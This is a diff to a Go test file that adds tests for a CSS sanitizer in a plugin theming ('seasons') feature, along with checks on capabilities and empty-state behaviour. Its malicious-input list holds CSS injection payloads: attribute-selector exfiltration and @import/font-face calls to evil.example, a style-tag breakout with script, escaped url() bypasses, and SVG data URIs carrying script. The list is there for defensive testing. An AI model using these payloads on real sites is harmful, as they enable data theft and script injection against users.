@@ -1,17 +1,20 @@
 package plugins
 
 import (
+	"context"
 	"encoding/json"
 	"strings"
 	"testing"
 	"time"
+
+	"github.com/braedonsaunders/ether/internal/store"
 )
 
 func TestParseSeasonsReplyDropsBadOccasions(t *testing.T) {
 	body := []byte(`{
 		"surfaces": ["console", "jellyfin", "nonsense"],
 		"occasions": [
-			{"id": "christmas", "name": "Christmas", "when": {"holidays": ["christmas"]}, "accent": "#e3424f", "css": ".ether-season::before{}"},
+			{"id": "christmas", "name": "Christmas", "when": {"holidays": ["christmas"]}, "accent": "#e3424f", "css": ".ether-season::before{content:\"\";}"},
 			{"id": "christmas", "name": "Duplicate"},
 			{"id": "Bad Id", "name": "x"},
 			{"id": "bad-when", "when": {"holidays": ["not-a-holiday"]}},
@@ -44,11 +47,60 @@ func TestParseSeasonsReplyDropsBadOccasions(t *testing.T) {
 	}
 }
 
+func TestSanitizeSeasonCSS(t *testing.T) {
+	valid := `/* snow */
+.ether-season::before {
+  content: ""; position: fixed; top: var(--season-top, 0px); pointer-events: none;
+  background: url("data:image/svg+xml,%3Csvg%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%20viewBox%3D%220%200%2010%2010%22%3E%3Cdefs%3E%3CradialGradient%20id%3D%22g%22%3E%3C%2FradialGradient%3E%3C%2Fdefs%3E%3Ccircle%20cx%3D%225%22%20cy%3D%225%22%20r%3D%224%22%20fill%3D%22url(%23g)%22%2F%3E%3C%2Fsvg%3E") no-repeat;
+  animation: ether-season-twinkle 3s ease-in-out infinite !important;
+}
+@keyframes ether-season-twinkle { 0%, 100% { opacity: .8; } 50% { opacity: 1; } }
+@media (max-width: 768px) { .ether-season::after { opacity: .5; } }`
+	got := sanitizeSeasonCSS(valid)
+	for _, want := range []string{
+		".ether-season::before",
+		`data:image/svg+xml,`,
+		"@keyframes ether-season-twinkle",
+		"@media (max-width: 768px)",
+		".ether-season::after",
+	} {
+		if !strings.Contains(got, want) {
+			t.Fatalf("valid CSS stripped %q:\n%s", want, got)
+		}
+	}
+	if strings.Contains(got, "!important") {
+		t.Fatalf("!important survived sanitization:\n%s", got)
+	}
+
+	malicious := []string{
+		`body { display: none; }`,
+		`.ether-season { display: none; }`,
+		`input[value^="a"] { background: url("https://evil.example/?a"); }`,
+		`@import url("https://evil.example/a.css");`,
+		`@font-face { font-family: x; src: url("https://evil.example/f.woff2"); }`,
+		`.ether-season::before { background: url("https://evil.example/p.png"); }`,
+		`.ether-season::before { background: url("/ether/api/config"); }`,
+		`.ether-season::before { content: "</style><script>alert(1)</script>"; }`,
+		`.ether-season::before { background: \75rl("https://evil.example/x"); }`,
+		`.ether-season::before { width: expression(alert(1)); }`,
+		`.ether-season::before { content: attr(data-secret); }`,
+		`.ether-season::before { pointer-events: auto; }`,
+		`.ether-season::before { background: url("data:image/svg+xml,%3Csvg%3E%3Cscript%3Ealert(1)%3C%2Fscript%3E%3C%2Fsvg%3E"); }`,
+		`.ether-season::before { background: url("data:image/svg+xml,%3Csvg%20onload%3Dalert(1)%3E%3C%2Fsvg%3E"); }`,
+		`.ether-season::before { background: url("data:image/svg+xml,%3Csvg%3E%3Cimage%20href%3D%22https%3A%2F%2Fevil.example%2Fx%22%2F%3E%3C%2Fsvg%3E"); }`,
+	}
+	for _, bad := range malicious {
+		if out := sanitizeSeasonCSS(bad); out != "" {
+			t.Errorf("malicious CSS not dropped:\ninput: %s\ngot:   %s", bad, out)
+		}
+	}
+}
+
 func TestPickSeasonPriorityViewersAndSurfaces(t *testing.T) {
 	reply, err := ParseSeasonsReply([]byte(`{
 		"surfaces": ["console", "portal", "jellyfin"],
 		"occasions": [
-			{"id": "spring", "name": "Spring", "when": {"months": [4]}, "css": "a{}"},
+			{"id": "spring", "name": "Spring", "when": {"months": [4]}, "css": ".ether-season::before{opacity:.8}"},
 			{"id": "birthday", "name": "Birthday", "priority": 100, "viewers": [7],
 			 "when": {"dates": [{"from": "04-10", "to": "04-10", "yearly": true}]},
 			 "greeting": "Happy birthday!"},
@@ -124,7 +176,7 @@ func TestCalendarActive(t *testing.T) {
 
 func TestManifestSeasonsRoute(t *testing.T) {
 	for route, ok := range map[string]bool{"/ether/seasons": true, "seasons": false, "/a?b": false, "": false} {
-		m := Manifest{Ether: &EtherBlock{Contributes: Contributes{Seasons: &SeasonsMeta{Route: route}}}}
+		m := Manifest{Ether: &EtherBlock{Capabilities: []Capability{CapUI}, Contributes: Contributes{Seasons: &SeasonsMeta{Route: route}}}}
 		var problems []string
 		validateContributes(m, func(field, msg string) { problems = append(problems, field) })
 		has := false
@@ -134,5 +186,30 @@ func TestManifestSeasonsRoute(t *testing.T) {
 		if has == ok {
 			t.Errorf("route %q: problems %v", route, problems)
 		}
+	}
+	// Seasons contribution requires the ui capability.
+	m := Manifest{Ether: &EtherBlock{Contributes: Contributes{Seasons: &SeasonsMeta{Route: "/ether/seasons"}}}}
+	var capErr bool
+	validateContributes(m, func(field, msg string) {
+		if field == "ether.capabilities" {
+			capErr = true
+		}
+	})
+	if !capErr {
+		t.Fatal("contributes.seasons accepted without ui capability")
+	}
+}
+
+func TestHasSeasonPluginsIsFalseWithNoPluginInstalled(t *testing.T) {
+	ctx := context.Background()
+	m := &Manager{store: &storage{db: store.OpenTest(t)}}
+	if m.HasSeasonPlugins(ctx) {
+		t.Fatal("expected HasSeasonPlugins false when empty")
+	}
+	if s := m.ActiveSeason(ctx, 1, SeasonSurfaceConsole); s != nil {
+		t.Fatalf("expected nil ActiveSeason, got %+v", s)
+	}
+	if choices := m.SeasonChoices(ctx, 1); len(choices) != 0 {
+		t.Fatalf("expected empty SeasonChoices, got %+v", choices)
 	}
 }
